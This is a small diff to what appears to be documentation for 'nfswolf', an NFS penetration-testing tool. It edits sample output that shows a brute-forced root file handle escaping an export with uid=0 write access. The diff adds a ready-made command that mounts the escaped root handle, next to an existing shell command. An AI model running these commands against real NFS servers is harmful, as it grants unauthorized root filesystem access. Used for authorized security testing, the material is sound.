@@ -149,8 +149,9 @@ Every valid handle is printed with its filesystem type, inode number, generation
       Writability: writable as uid=0 (advisory; rw export, root not squashed)
       Root handle: 01000702000002000000000000000000000000006ea718660ea71866
 
-      Next steps:
+      Next steps: Copy the handle above and use it with:
         nfswolf shell 10.0.0.1 --handle 01000702000002000000000000000000000000006ea718660ea71866
+        nfswolf mount 10.0.0.1 /mnt/escaped --handle 01000702000002000000000000000000000000006ea718660ea71866
 
     [*] Probed 501 candidates, 498 STALE
     ```
